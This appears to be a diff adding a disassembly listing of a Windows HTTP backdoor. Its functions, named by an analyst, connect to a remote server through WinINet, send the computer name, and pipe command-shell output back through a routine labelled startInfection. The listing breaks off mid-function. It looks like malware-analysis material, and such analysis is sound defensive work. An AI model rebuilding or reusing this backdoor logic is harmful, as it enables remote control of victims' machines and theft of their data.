@@ -1,0 +1,4669 @@
+.text:00401000 _text           segment para public 'CODE' use32
+.text:00401000                 assume cs:_text
+.text:00401000
+.text:00401000                 assume es:nothing, ss:nothing, ds:_data, fs:nothing, gs:nothing
+.text:00401000
+.text:00401000 loc_401000:
+.text:00401000                 push    esi
+.text:00401001                 mov     esi, ecx
+.text:00401003                 call    MakeClean
+.text:00401008                 test    byte ptr [esp+8], 1
+.text:0040100D                 jz      short loc_401016
+.text:0040100F                 push    esi
+.text:00401010                 call    ??3@YAXPAX@Z
+.text:00401015                 pop     ecx
+.text:00401016
+.text:00401016 loc_401016:
+.text:00401016                 mov     eax, esi
+.text:00401018                 pop     esi
+.text:00401019                 retn    4
+.text:0040101C
+.text:0040101C
+.text:0040101C
+.text:0040101C
+.text:0040101C
+.text:0040101C
+.text:0040101C
+.text:0040101C InitializeStruct proc near
+.text:0040101C
+.text:0040101C
+.text:0040101C Str             = dword ptr  8
+.text:0040101C arg_4           = dword ptr  0Ch
+.text:0040101C arg_8           = dword ptr  10h
+.text:0040101C arg_C           = dword ptr  14h
+.text:0040101C arg_10          = dword ptr  18h
+.text:0040101C arg_14          = dword ptr  1Ch
+.text:0040101C
+.text:0040101C                 push    ebp
+.text:0040101D                 mov     ebp, esp
+.text:0040101F                 push    esi
+.text:00401020                 mov     esi, ecx
+.text:00401022                 push    [ebp+Str]
+.text:00401025                 xor     eax, eax
+.text:00401027                 mov     [esi+4], eax
+.text:0040102A                 mov     [esi+8], eax
+.text:0040102D                 mov     [esi+0Ch], eax
+.text:00401030                 mov     [esi+14h], eax
+.text:00401033                 mov     [esi+18h], eax
+.text:00401036                 mov     [esi+1Ch], eax
+.text:00401039                 mov     [esi+20h], eax
+.text:0040103C                 mov     eax, [ebp+arg_10]
+.text:0040103F                 mov     [esi+24h], eax
+.text:00401042                 mov     eax, [ebp+arg_14]
+.text:00401045                 mov     dword ptr [esi], offset off_403150
+.text:0040104B                 mov     [esi+10h], eax
+.text:0040104E                 call    UpdateString
+.text:0040104E
+.text:00401053                 push    [ebp+arg_8]
+.text:00401056                 mov     ecx, esi
+.text:00401058                 call    EnsureTrailingSlash
+.text:00401058
+.text:0040105D                 push    [ebp+arg_4]
+.text:00401060                 mov     ecx, esi
+.text:00401062                 call    UpdateString2
+.text:00401067                 push    [ebp+arg_C]
+.text:0040106A                 mov     ecx, esi
+.text:0040106C                 call    UpdateString3
+.text:00401071                 mov     eax, esi
+.text:00401073                 pop     esi
+.text:00401074                 pop     ebp
+.text:00401075                 retn    18h
+.text:00401075 InitializeStruct endp
+.text:00401075
+.text:00401078
+.text:00401078
+.text:00401078
+.text:00401078
+.text:00401078 MakeClean       proc near
+.text:00401078
+.text:00401078                 push    esi
+.text:00401079                 mov     esi, ecx
+.text:0040107B                 mov     dword ptr [esi], offset off_403150
+.text:0040107B
+.text:00401081                 call    CloseConnection
+.text:00401086                 mov     eax, [esi+18h]
+.text:00401089                 test    eax, eax
+.text:0040108B                 jz      short delete_lpszAgent
+.text:0040108D                 push    eax
+.text:0040108E                 call    ??3@YAXPAX@Z
+.text:00401093                 pop     ecx
+.text:00401094
+.text:00401094 delete_lpszAgent:
+.text:00401094                 mov     eax, [esi+1Ch]
+.text:00401097                 test    eax, eax
+.text:00401099                 jz      short delete_lpszObjectName
+.text:0040109B                 push    eax
+.text:0040109C                 call    ??3@YAXPAX@Z
+.text:004010A1                 pop     ecx
+.text:004010A2
+.text:004010A2 delete_lpszObjectName:
+.text:004010A2                 mov     eax, [esi+14h]
+.text:004010A5                 test    eax, eax
+.text:004010A7                 jz      short delete_HTTTPRequestHeaders
+.text:004010A9                 push    eax
+.text:004010AA                 call    ??3@YAXPAX@Z
+.text:004010AF                 pop     ecx
+.text:004010B0
+.text:004010B0 delete_HTTTPRequestHeaders:
+.text:004010B0                 mov     esi, [esi+20h]
+.text:004010B3                 test    esi, esi
+.text:004010B5                 jz      short finishMakeClean
+.text:004010B7                 push    esi
+.text:004010B8                 call    ??3@YAXPAX@Z
+.text:004010BD                 pop     ecx
+.text:004010BE
+.text:004010BE finishMakeClean:
+.text:004010BE                 pop     esi
+.text:004010BF                 retn
+.text:004010BF MakeClean       endp
+.text:004010BF
+.text:004010C0
+.text:004010C0
+.text:004010C0
+.text:004010C0
+.text:004010C0 EstablishConnection proc near
+.text:004010C0
+.text:004010C0
+.text:004010C0 var_4           = dword ptr -4
+.text:004010C0
+.text:004010C0                 push    ecx
+.text:004010C1                 push    ebx
+.text:004010C2                 push    ebp
+.text:004010C3                 push    esi
+.text:004010C4                 xor     ebp, ebp
+.text:004010C6                 push    edi
+.text:004010C7                 push    ebp
+.text:004010C8                 push    ebp
+.text:004010C9                 mov     esi, ecx
+.text:004010CB                 push    ebp
+.text:004010CC                 push    ebp
+.text:004010CD                 push    dword ptr [esi+1Ch]
+.text:004010D0                 call    ds:InternetOpenA
+.text:004010D6                 cmp     eax, ebp
+.text:004010D8                 mov     [esi+4], eax
+.text:004010DB                 jz      failed
+.text:004010E1                 cmp     [esi+10h], ebp
+.text:004010E4                 lea     ebx, [esi+10h]
+.text:004010E7                 jz      short setupHTTPs
+.text:004010E9                 mov     edi, ds:InternetSetOptionA
+.text:004010EF                 push    4
+.text:004010F1                 push    ebx
+.text:004010F2                 push    5
+.text:004010F4                 push    eax
+.text:004010F5                 call    edi
+.text:004010F7                 push    4
+.text:004010F9                 push    ebx
+.text:004010FA                 push    2
+.text:004010FC                 push    dword ptr [esi+4]
+.text:004010FF                 call    edi
+.text:00401101                 push    4
+.text:00401103                 push    ebx
+.text:00401104                 push    6
+.text:00401106                 push    dword ptr [esi+4]
+.text:00401109                 call    edi
+.text:0040110B                 mov     [esp+14h+var_4], eax
+.text:0040110F
+.text:0040110F setupHTTPs:
+.text:0040110F                 cmp     [esi+24h], ebp
+.text:00401112                 jz      short setupHTTP
+.text:00401114                 mov     ebx, 84803100h
+.text:00401114
+.text:00401119                 mov     eax, 1BBh
+.text:0040111E                 jmp     short Connect
+.text:00401120
+.text:00401120
+.text:00401120 setupHTTP:
+.text:00401120                 push    50h
+.text:00401122                 mov     ebx, 84000100h
+.text:00401122
+.text:00401127                 pop     eax
+.text:00401128
+.text:00401128 Connect:
+.text:00401128                 push    ebp
+.text:00401129                 push    ebp
+.text:0040112A                 mov     edi, offset szReferrer
+.text:0040112F                 push    3
+.text:00401131                 push    edi
+.text:00401132                 push    edi
+.text:00401133                 push    eax
+.text:00401134                 push    dword ptr [esi+18h]
+.text:00401137                 push    dword ptr [esi+4]
+.text:0040113A                 call    ds:InternetConnectA
+.text:00401140                 cmp     eax, ebp
+.text:00401142                 mov     [esi+8], eax
+.text:00401145                 jz      short failed
+.text:00401147                 push    ebp
+.text:00401148                 push    ebx
+.text:00401149                 push    ebp
+.text:0040114A                 push    edi
+.text:0040114B                 push    ebp
+.text:0040114C                 push    dword ptr [esi+14h]
+.text:0040114F                 push    offset szVerb
+.text:00401154                 push    eax
+.text:00401155                 call    ds:HttpOpenRequestA
+.text:0040115B                 cmp     eax, ebp
+.text:0040115D                 mov     [esi+0Ch], eax
+.text:00401160                 jnz     short addRequestHeaders
+.text:00401162
+.text:00401162 failed:
+.text:00401162
+.text:00401162                 xor     eax, eax
+.text:00401164                 jmp     short finishEstablishConnection
+.text:00401166
+.text:00401166
+.text:00401166 addRequestHeaders:
+.text:00401166                 mov     eax, [esi+20h]
+.text:00401169                 cmp     eax, ebp
+.text:0040116B                 jz      short setReturnValue
+.text:0040116D                 push    eax
+.text:0040116E                 call    strlen
+.text:00401173                 test    eax, eax
+.text:00401175                 pop     ecx
+.text:00401176                 jz      short setReturnValue
+.text:00401178                 push    20000000h
+.text:0040117D                 push    0FFFFFFFFh
+.text:0040117F                 push    dword ptr [esi+20h]
+.text:00401182                 push    dword ptr [esi+0Ch]
+.text:00401185                 call    ds:HttpAddRequestHeadersA
+.text:0040118B                 mov     [esp+14h+var_4], eax
+.text:0040118F
+.text:0040118F setReturnValue:
+.text:0040118F
+.text:0040118F                 mov     eax, [esp+14h+var_4]
+.text:00401193
+.text:00401193 finishEstablishConnection:
+.text:00401193                 pop     edi
+.text:00401194                 pop     esi
+.text:00401195                 pop     ebp
+.text:00401196                 pop     ebx
+.text:00401197                 pop     ecx
+.text:00401198                 retn
+.text:00401198 EstablishConnection endp
+.text:00401198
+.text:00401199
+.text:00401199
+.text:00401199
+.text:00401199
+.text:00401199
+.text:00401199
+.text:00401199 UpdateString    proc near
+.text:00401199
+.text:00401199
+.text:00401199 Str             = dword ptr  4
+.text:00401199
+.text:00401199                 push    ebx
+.text:0040119A                 mov     ebx, [esp+4+Str]
+.text:0040119E                 push    esi
+.text:0040119F                 mov     esi, ecx
+.text:004011A1                 test    ebx, ebx
+.text:004011A3                 jnz     short StartProcessing
+.text:004011A5                 xor     eax, eax
+.text:004011A7                 jmp     short EndProcessing
+.text:004011A9
+.text:004011A9
+.text:004011A9 StartProcessing:
+.text:004011A9                 push    edi
+.text:004011AA                 push    ebx
+.text:004011AB                 call    strlen
+.text:004011B0                 mov     edi, eax
+.text:004011B2                 mov     eax, [esi+18h]
+.text:004011B5                 test    eax, eax
+.text:004011B7                 pop     ecx
+.text:004011B8                 jz      short Continue
+.text:004011BA                 push    eax
+.text:004011BB                 call    ??3@YAXPAX@Z
+.text:004011C0                 pop     ecx
+.text:004011C1
+.text:004011C1 Continue:
+.text:004011C1                 inc     edi
+.text:004011C2                 push    edi
+.text:004011C3                 call    ??2@YAPAXI@Z
+.text:004011C8                 push    ebx
+.text:004011C9                 push    eax
+.text:004011CA                 mov     [esi+18h], eax
+.text:004011CD                 call    strcpy
+.text:004011D2                 add     esp, 0Ch
+.text:004011D5                 push    1
+.text:004011D7                 pop     eax
+.text:004011D8                 pop     edi
+.text:004011D9
+.text:004011D9 EndProcessing:
+.text:004011D9                 pop     esi
+.text:004011DA                 pop     ebx
+.text:004011DB                 retn    4
+.text:004011DB UpdateString    endp
+.text:004011DB
+.text:004011DE
+.text:004011DE
+.text:004011DE
+.text:004011DE
+.text:004011DE
+.text:004011DE
+.text:004011DE EnsureTrailingSlash proc near
+.text:004011DE
+.text:004011DE
+.text:004011DE Str             = dword ptr  4
+.text:004011DE
+.text:004011DE                 push    ebx
+.text:004011DF                 mov     ebx, [esp+4+Str]
+.text:004011E3                 push    esi
+.text:004011E4                 mov     esi, ecx
+.text:004011E6                 test    ebx, ebx
+.text:004011E8                 jnz     short validstring
+.text:004011EA                 xor     eax, eax
+.text:004011EC                 jmp     short Cleanup
+.text:004011EE
+.text:004011EE
+.text:004011EE validstring:
+.text:004011EE                 push    edi
+.text:004011EF                 push    ebx
+.text:004011F0                 call    strlen
+.text:004011F5                 mov     edi, eax
+.text:004011F7                 mov     eax, [esi+14h]
+.text:004011FA                 test    eax, eax
+.text:004011FC                 pop     ecx
+.text:004011FD                 jz      short allocateAndCopy
+.text:004011FF                 push    eax
+.text:00401200                 call    ??3@YAXPAX@Z
+.text:00401205                 pop     ecx
+.text:00401206
+.text:00401206 allocateAndCopy:
+.text:00401206                 lea     eax, [edi+2]
+.text:00401209                 push    eax
+.text:0040120A                 call    ??2@YAPAXI@Z
+.text:0040120F                 push    ebx
+.text:00401210                 push    eax
+.text:00401211                 mov     [esi+14h], eax
+.text:00401214                 call    strcpy
+.text:00401219                 mov     eax, [esi+14h]
+.text:0040121C                 add     esp, 0Ch
+.text:0040121F                 add     eax, edi
+.text:00401221                 cmp     byte ptr [eax-1], 2Fh
+.text:00401225                 jz      short AddSlash
+.text:00401227                 mov     byte ptr [eax], 2Fh
+.text:0040122A                 mov     eax, [esi+14h]
+.text:0040122D                 and     byte ptr [eax+edi+1], 0
+.text:00401232
+.text:00401232 AddSlash:
+.text:00401232                 push    1
+.text:00401234                 pop     eax
+.text:00401235                 pop     edi
+.text:00401236
+.text:00401236 Cleanup:
+.text:00401236                 pop     esi
+.text:00401237                 pop     ebx
+.text:00401238                 retn    4
+.text:00401238 EnsureTrailingSlash endp
+.text:00401238
+.text:0040123B
+.text:0040123B
+.text:0040123B
+.text:0040123B
+.text:0040123B
+.text:0040123B UpdateString2   proc near
+.text:0040123B
+.text:0040123B Str             = dword ptr  4
+.text:0040123B
+.text:0040123B                 push    ebx
+.text:0040123C                 mov     ebx, [esp+4+Str]
+.text:00401240                 push    esi
+.text:00401241                 mov     esi, ecx
+.text:00401243                 test    ebx, ebx
+.text:00401245                 jnz     short loc_40124B
+.text:00401247                 xor     eax, eax
+.text:00401249                 jmp     short loc_40127B
+.text:0040124B
+.text:0040124B
+.text:0040124B loc_40124B:
+.text:0040124B                 push    edi
+.text:0040124C                 push    ebx
+.text:0040124D                 call    strlen
+.text:00401252                 mov     edi, eax
+.text:00401254                 mov     eax, [esi+1Ch]
+.text:00401257                 test    eax, eax
+.text:00401259                 pop     ecx
+.text:0040125A                 jz      short loc_401263
+.text:0040125C                 push    eax
+.text:0040125D                 call    ??3@YAXPAX@Z
+.text:00401262                 pop     ecx
+.text:00401263
+.text:00401263 loc_401263:
+.text:00401263                 inc     edi
+.text:00401264                 push    edi
+.text:00401265                 call    ??2@YAPAXI@Z
+.text:0040126A                 push    ebx
+.text:0040126B                 push    eax
+.text:0040126C                 mov     [esi+1Ch], eax
+.text:0040126F                 call    strcpy
+.text:00401274                 add     esp, 0Ch
+.text:00401277                 push    1
+.text:00401279                 pop     eax
+.text:0040127A                 pop     edi
+.text:0040127B
+.text:0040127B loc_40127B:
+.text:0040127B                 pop     esi
+.text:0040127C                 pop     ebx
+.text:0040127D                 retn    4
+.text:0040127D UpdateString2   endp
+.text:0040127D
+.text:00401280
+.text:00401280
+.text:00401280
+.text:00401280
+.text:00401280
+.text:00401280 UpdateString3   proc near
+.text:00401280
+.text:00401280
+.text:00401280 Str             = dword ptr  4
+.text:00401280
+.text:00401280                 push    ebx
+.text:00401281                 mov     ebx, [esp+4+Str]
+.text:00401285                 push    esi
+.text:00401286                 mov     esi, ecx
+.text:00401288                 test    ebx, ebx
+.text:0040128A                 jnz     short loc_401290
+.text:0040128C                 xor     eax, eax
+.text:0040128E                 jmp     short loc_4012C0
+.text:00401290
+.text:00401290
+.text:00401290 loc_401290:
+.text:00401290                 push    edi
+.text:00401291                 push    ebx
+.text:00401292                 call    strlen
+.text:00401297                 mov     edi, eax
+.text:00401299                 mov     eax, [esi+20h]
+.text:0040129C                 test    eax, eax
+.text:0040129E                 pop     ecx
+.text:0040129F                 jz      short loc_4012A8
+.text:004012A1                 push    eax
+.text:004012A2                 call    ??3@YAXPAX@Z
+.text:004012A7                 pop     ecx
+.text:004012A8
+.text:004012A8 loc_4012A8:
+.text:004012A8                 inc     edi
+.text:004012A9                 push    edi
+.text:004012AA                 call    ??2@YAPAXI@Z
+.text:004012AF                 push    ebx
+.text:004012B0                 push    eax
+.text:004012B1                 mov     [esi+20h], eax
+.text:004012B4                 call    strcpy
+.text:004012B9                 add     esp, 0Ch
+.text:004012BC                 push    1
+.text:004012BE                 pop     eax
+.text:004012BF                 pop     edi
+.text:004012C0
+.text:004012C0 loc_4012C0:
+.text:004012C0                 pop     esi
+.text:004012C1                 pop     ebx
+.text:004012C2                 retn    4
+.text:004012C2 UpdateString3   endp
+.text:004012C2
+.text:004012C5
+.text:004012C5
+.text:004012C5
+.text:004012C5
+.text:004012C5
+.text:004012C5
+.text:004012C5
+.text:004012C5 sendHttpHeaders proc near
+.text:004012C5
+.text:004012C5
+.text:004012C5 Buffer          = byte ptr -4Ch
+.text:004012C5 dwBufferLength  = dword ptr -0Ch
+.text:004012C5 var_8           = dword ptr -8
+.text:004012C5 var_4           = byte ptr -4
+.text:004012C5 var_3           = byte ptr -3
+.text:004012C5 lpOptional      = dword ptr  8
+.text:004012C5 dwOptionalLength= dword ptr  0Ch
+.text:004012C5
+.text:004012C5                 push    ebp
+.text:004012C6                 mov     ebp, esp
+.text:004012C8                 sub     esp, 4Ch
+.text:004012CB                 push    esi
+.text:004012CC                 mov     esi, ecx
+.text:004012CE                 cmp     dword ptr [esi+0Ch], 0
+.text:004012D2                 jnz     short validRequest
+.text:004012D4                 xor     eax, eax
+.text:004012D6                 jmp     loc_40138A
+.text:004012DB
+.text:004012DB
+.text:004012DB validRequest:
+.text:004012DB                 push    ebx
+.text:004012DC                 push    edi
+.text:004012DD                 push    [ebp+dwOptionalLength]
+.text:004012E0                 mov     edi, ds:sprintf
+.text:004012E6                 lea     eax, [ebp+Buffer]
+.text:004012E9                 push    offset Format
+.text:004012EE                 push    eax
+.text:004012EF                 call    edi
+.text:004012F1                 mov     ebx, ds:HttpAddRequestHeadersA
+.text:004012F7                 add     esp, 0Ch
+.text:004012FA                 lea     eax, [ebp+Buffer]
+.text:004012FD                 push    0A0000000h
+.text:00401302                 push    0FFFFFFFFh
+.text:00401304                 push    eax
+.text:00401305                 push    dword ptr [esi+0Ch]
+.text:00401308
+.text:00401308 retryHeaderAdd:
+.text:00401308                 call    ebx
+.text:0040130A                 push    [ebp+dwOptionalLength]
+.text:0040130D                 push    [ebp+lpOptional]
+.text:00401310                 push    0
+.text:00401312                 push    0
+.text:00401314                 push    dword ptr [esi+0Ch]
+.text:00401317                 call    ds:HttpSendRequestA
+.text:0040131D                 test    eax, eax
+.text:0040131F                 mov     [ebp+var_8], eax
+.text:00401322                 jnz     short loc_401385
+.text:00401324                 call    ds:GetLastError
+.text:0040132A                 cmp     eax, 2F0Dh
+.text:0040132F                 jnz     short loc_401385
+.text:00401331                 lea     eax, [ebp+dwBufferLength]
+.text:00401334                 mov     [ebp+dwBufferLength], 4
+.text:0040133B                 push    eax
+.text:0040133C                 lea     eax, [ebp+var_4]
+.text:0040133F                 push    eax
+.text:00401340                 push    1Fh
+.text:00401342                 push    dword ptr [esi+0Ch]
+.text:00401345                 call    ds:InternetQueryOptionA
+.text:0040134B                 or      [ebp+var_3], 1
+.text:0040134F                 lea     eax, [ebp+var_4]
+.text:00401352                 push    4
+.text:00401354                 push    eax
+.text:00401355                 push    1Fh
+.text:00401357                 push    dword ptr [esi+0Ch]
+.text:0040135A                 call    ds:InternetSetOptionA
+.text:0040135A
+.text:00401360                 test    eax, eax
+.text:00401362                 jz      short loc_401385
+.text:00401364                 push    [ebp+dwOptionalLength]
+.text:00401367                 lea     eax, [ebp+Buffer]
+.text:0040136A                 push    offset Format
+.text:0040136F                 push    eax
+.text:00401370                 call    edi
+.text:00401372                 add     esp, 0Ch
+.text:00401375                 lea     eax, [ebp+Buffer]
+.text:00401378                 push    0A0000000h
+.text:0040137D                 push    0FFFFFFFFh
+.text:0040137F                 push    eax
+.text:00401380                 push    dword ptr [esi+0Ch]
+.text:00401383                 jmp     short retryHeaderAdd
+.text:00401385
+.text:00401385
+.text:00401385 loc_401385:
+.text:00401385
+.text:00401385                 mov     eax, [ebp+var_8]
+.text:00401388                 pop     edi
+.text:00401389                 pop     ebx
+.text:0040138A
+.text:0040138A loc_40138A:
+.text:0040138A                 pop     esi
+.text:0040138B                 leave
+.text:0040138C                 retn    8
+.text:0040138C sendHttpHeaders endp
+.text:0040138C
+.text:0040138F
+.text:0040138F
+.text:0040138F
+.text:0040138F
+.text:0040138F
+.text:0040138F ReadInternetFileData proc near
+.text:0040138F
+.text:0040138F
+.text:0040138F lpBuffer        = dword ptr  4
+.text:0040138F dwNumberOfBytesToRead= dword ptr  8
+.text:0040138F lpdwNumberOfBytesRead= dword ptr  0Ch
+.text:0040138F
+.text:0040138F                 push    [esp+lpdwNumberOfBytesRead]
+.text:00401393                 push    [esp+4+dwNumberOfBytesToRead]
+.text:00401397                 push    [esp+8+lpBuffer]
+.text:0040139B                 push    dword ptr [ecx+0Ch]
+.text:0040139E                 call    ds:InternetReadFile
+.text:0040139E
+.text:004013A4                 retn    0Ch
+.text:004013A4 ReadInternetFileData endp
+.text:004013A4
+.text:004013A7
+.text:004013A7
+.text:004013A7
+.text:004013A7
+.text:004013A7
+.text:004013A7 sendOverHTTP    proc near
+.text:004013A7
+.text:004013A7
+.text:004013A7 Str             = dword ptr  4
+.text:004013A7
+.text:004013A7                 push    esi
+.text:004013A8                 mov     esi, [esp+4+Str]
+.text:004013AC                 push    edi
+.text:004013AD                 mov     edi, ecx
+.text:004013AF                 test    esi, esi
+.text:004013B1                 jnz     short loc_4013B7
+.text:004013B3                 xor     eax, eax
+.text:004013B5                 jmp     short loc_4013C7
+.text:004013B7
+.text:004013B7
+.text:004013B7 loc_4013B7:
+.text:004013B7                 push    esi
+.text:004013B8                 call    strlen
+.text:004013BD                 pop     ecx
+.text:004013BE                 push    eax
+.text:004013BF                 push    esi
+.text:004013C0                 mov     ecx, edi
+.text:004013C2                 call    sendHttpHeaders
+.text:004013C7
+.text:004013C7 loc_4013C7:
+.text:004013C7                 pop     edi
+.text:004013C8                 pop     esi
+.text:004013C9                 retn    4
+.text:004013C9 sendOverHTTP    endp
+.text:004013C9
+.text:004013CC
+.text:004013CC
+.text:004013CC
+.text:004013CC
+.text:004013CC CloseConnection proc near
+.text:004013CC
+.text:004013CC                 push    esi
+.text:004013CD                 mov     esi, ecx
+.text:004013CF                 push    edi
+.text:004013D0                 mov     edi, ds:InternetCloseHandle
+.text:004013D6                 mov     eax, [esi+0Ch]
+.text:004013D9                 test    eax, eax
+.text:004013DB                 jz      short CloseInternetConnectA
+.text:004013DD                 push    eax
+.text:004013DE                 call    edi
+.text:004013E0                 and     dword ptr [esi+0Ch], 0
+.text:004013E4
+.text:004013E4 CloseInternetConnectA:
+.text:004013E4                 mov     eax, [esi+8]
+.text:004013E7                 test    eax, eax
+.text:004013E9                 jz      short CloseInternetOpenA
+.text:004013EB                 push    eax
+.text:004013EC                 call    edi
+.text:004013EE                 and     dword ptr [esi+8], 0
+.text:004013F2
+.text:004013F2 CloseInternetOpenA:
+.text:004013F2                 mov     eax, [esi+4]
+.text:004013F5                 test    eax, eax
+.text:004013F7                 jz      short finishClosingConnection
+.text:004013F9                 push    eax
+.text:004013FA                 call    edi
+.text:004013FC                 and     dword ptr [esi+4], 0
+.text:00401400
+.text:00401400 finishClosingConnection:
+.text:00401400                 push    1
+.text:00401402                 pop     eax
+.text:00401403                 pop     edi
+.text:00401404                 pop     esi
+.text:00401405                 retn
+.text:00401405 CloseConnection endp
+.text:00401405
+.text:00401406
+.text:00401406
+.text:00401406
+.text:00401406
+.text:00401406
+.text:00401406
+.text:00401406 startInfection  proc near
+.text:00401406
+.text:00401406 var_290         = dword ptr -290h
+.text:00401406 NameBuffer      = byte ptr -280h
+.text:00401406 Buffer          = byte ptr -17Ch
+.text:00401406 var_74          = _SECURITY_ATTRIBUTES ptr -74h
+.text:00401406 PipeAttributes  = _SECURITY_ATTRIBUTES ptr -68h
+.text:00401406 var_5C          = dword ptr -5Ch
+.text:00401406 var_34          = dword ptr -34h
+.text:00401406 var_30          = dword ptr -30h
+.text:00401406 hReadPipe       = dword ptr -2Ch
+.text:00401406 var_28          = dword ptr -28h
+.text:00401406 hWritePipe      = dword ptr -24h
+.text:00401406 hObject         = dword ptr -20h
+.text:00401406 computerName    = dword ptr -1Ch
+.text:00401406 hFile           = dword ptr -18h
+.text:00401406 nSize           = dword ptr -14h
+.text:00401406 dwNumberOfBytesRead= dword ptr -10h
+.text:00401406 var_C           = dword ptr -0Ch
+.text:00401406 var_4           = dword ptr -4
+.text:00401406 arg_0           = dword ptr  8
+.text:00401406 Str             = dword ptr  0Ch
+.text:00401406 Destination     = dword ptr  10h
+.text:00401406 String2         = dword ptr  14h
+.text:00401406
+.text:00401406
+.text:00401406
+.text:00401406
+.text:00401406                 mov     eax, offset loc_402C50
+.text:0040140B                 call    __EH_prolog
+.text:00401410                 sub     esp, 274h
+.text:00401416                 push    ebx
+.text:00401417                 push    esi
+.text:00401418                 push    edi
+.text:00401419                 xor     ebx, ebx
+.text:0040141B                 xor     edi, edi
+.text:0040141D                 cmp     [ebp+arg_0], ebx
+.text:00401420                 mov     [ebp+var_30], ebx
+.text:00401423                 mov     [ebp+var_28], ebx
+.text:00401426                 mov     shellRunning, ebx
+.text:0040142C                 jz      finishInfection
+.text:00401432                 cmp     [ebp+Str], ebx
+.text:00401435                 jz      finishInfection
+.text:0040143B                 push    400h
+.text:00401440                 call    ??2@YAPAXI@Z
+.text:00401445                 mov     esi, eax
+.text:00401447                 pop     ecx
+.text:00401448                 cmp     esi, ebx
+.text:0040144A                 mov     [ebp+var_34], esi
+.text:0040144D                 jz      finishInfection
+.text:00401453                 push    offset Source
+.text:00401453
+.text:00401453
+.text:00401453
+.text:00401453
+.text:00401453
+.text:00401453
+.text:00401458                 push    esi
+.text:00401459                 call    strcpy
+.text:0040145E                 push    offset aComputer
+.text:00401463                 push    esi
+.text:00401464                 call    strcat
+.text:00401469                 push    esi
+.text:0040146A                 call    strlen
+.text:0040146F                 add     esp, 14h
+.text:00401472                 lea     ecx, [ebp+nSize]
+.text:00401475                 add     eax, esi
+.text:00401475
+.text:00401477                 mov     [ebp+nSize], 10h
+.text:0040147E                 push    ecx
+.text:0040147F                 push    eax
+.text:00401480                 mov     [ebp+computerName], eax
+.text:00401483                 call    ds:GetComputerNameA
+.text:00401489                 push    36EE80h
+.text:0040148E                 lea     ecx, [ebp+var_5C]
+.text:00401491                 push    [ebp+String2]
+.text:00401494                 push    esi
+.text:00401495                 push    [ebp+Destination]
+.text:00401498                 push    [ebp+Str]
+.text:0040149B                 push    [ebp+arg_0]
+.text:0040149E                 call    InitializeStruct
+.text:004014A3
+.text:004014A3                 mov     [ebp+var_4], ebx
+.text:004014A6
+.text:004014A6 RetryWithDelay:
+.text:004014A6                 lea     ecx, [ebp+var_5C]
+.text:004014A9                 call    EstablishConnection
+.text:004014AE                 cmp     eax, ebx
+.text:004014B0                 jnz     short MemorySetup
+.text:004014B2                 lea     ecx, [ebp+var_5C]
+.text:004014B5                 call    CloseConnection
+.text:004014BA                 push    0EA60h
+.text:004014BF                 inc     edi
+.text:004014C0                 call    ds:Sleep
+.text:004014C6                 cmp     edi, 5
+.text:004014C9                 jb      short RetryWithDelay
+.text:004014CB
+.text:004014CB MemorySetup:
+.text:004014CB                 cmp     edi, 5
+.text:004014CE                 jz      exitInfection
+.text:004014D4                 push    10000h
+.text:004014D9                 call    ??2@YAPAXI@Z
+.text:004014DE                 mov     [ebp+Str], eax
+.text:004014E1                 mov     [esp+290h+var_290], 1000h
+.text:004014E8                 call    ??2@YAPAXI@Z
+.text:004014ED                 cmp     [ebp+Str], ebx
+.text:004014F0                 pop     ecx
+.text:004014F1                 mov     [ebp+String2], eax
+.text:004014F4                 jz      exitInfection
+.text:004014FA                 cmp     eax, ebx
+.text:004014FC                 jz      exitInfection
+.text:00401502                 push    200h
+.text:00401507                 call    ??2@YAPAXI@Z
+.text:0040150C                 cmp     eax, ebx
+.text:0040150E                 pop     ecx
+.text:0040150F                 mov     [ebp+Destination], eax
+.text:00401512                 jz      exitInfection
+.text:00401518                 push    0Ch
+.text:0040151A                 lea     eax, [ebp+PipeAttributes]
+.text:0040151D                 pop     edi
+.text:0040151E                 mov     esi, ds:CreatePipe
+.text:00401524                 push    ebx
+.text:00401525                 push    eax
+.text:00401526                 lea     eax, [ebp+hWritePipe]
+.text:00401529                 mov     [ebp+PipeAttributes.nLength], edi
+.text:0040152C                 push    eax
+.text:0040152D                 lea     eax, [ebp+hReadPipe]
+.text:00401530                 push    eax
+.text:00401531                 mov     [ebp+PipeAttributes.bInheritHandle], 1
+.text:00401538                 mov     [ebp+PipeAttributes.lpSecurityDescriptor], ebx
+.text:0040153B                 call    esi
+.text:0040153D                 test    eax, eax
+.text:0040153F                 jz      exitAndDelete_var_34
+.text:00401545                 lea     eax, [ebp+var_74]
+.text:00401548                 push    ebx
+.text:00401549                 push    eax
+.text:0040154A                 lea     eax, [ebp+hFile]
+.text:0040154D                 push    eax
+.text:0040154E                 lea     eax, [ebp+hObject]
+.text:00401551                 push    eax
+.text:00401552                 mov     [ebp+var_74.nLength], edi
+.text:00401555                 mov     [ebp+var_74.bInheritHandle], 1
+.text:0040155C                 mov     [ebp+var_74.lpSecurityDescriptor], ebx
+.text:0040155F                 call    esi
+.text:00401561                 test    eax, eax
+.text:00401563                 jz      exitAndDelete_var_34
+.text:00401569                 lea     eax, [ebp+Buffer]
+.text:0040156F                 push    104h
+.text:00401574                 push    eax
+.text:00401575                 call    ds:GetWindowsDirectoryA
+.text:0040157B                 lea     eax, [ebp+Buffer]
+.text:00401581                 push    offset aTasks
+.text:00401586                 push    eax
+.text:00401587                 call    strcat
+.text:0040158C                 pop     ecx
+.text:0040158D                 lea     eax, [ebp+Buffer]
+.text:00401593                 pop     ecx
+.text:00401594                 push    eax
+.text:00401595                 call    ds:SetCurrentDirectoryA
+.text:0040159B                 push    [ebp+computerName]
+.text:0040159E                 push    offset aSConnected
+.text:004015A3                 push    [ebp+Str]
+.text:004015A6                 call    ds:sprintf
+.text:004015AC                 push    [ebp+Str]
+.text:004015AF                 call    strlen
+.text:004015B4                 add     esp, 10h
+.text:004015B7
+.text:004015B7 IterateThroughCommands:
+.text:004015B7                 mov     esi, eax
+.text:004015B9
+.text:004015B9 initialCheck:
+.text:004015B9
+.text:004015B9                 xor     edi, edi
+.text:004015BB                 cmp     shellRunning, ebx
+.text:004015C1                 jz      short checkConditions
+.text:004015C3                 cmp     esi, ebx
+.text:004015C5                 jnz     short checkConditions
+.text:004015C7                 push    [ebp+var_30]
+.text:004015CA                 mov     eax, [ebp+Str]
+.text:004015CD                 push    eax
+.text:004015CE                 mov     [eax], bl
+.text:004015D0                 push    [ebp+hReadPipe]
+.text:004015D3                 call    MonitorAndGetProcessData
+.text:004015D8                 add     esp, 0Ch
+.text:004015DB                 mov     esi, eax
+.text:004015DD
+.text:004015DD checkConditions:
+.text:004015DD
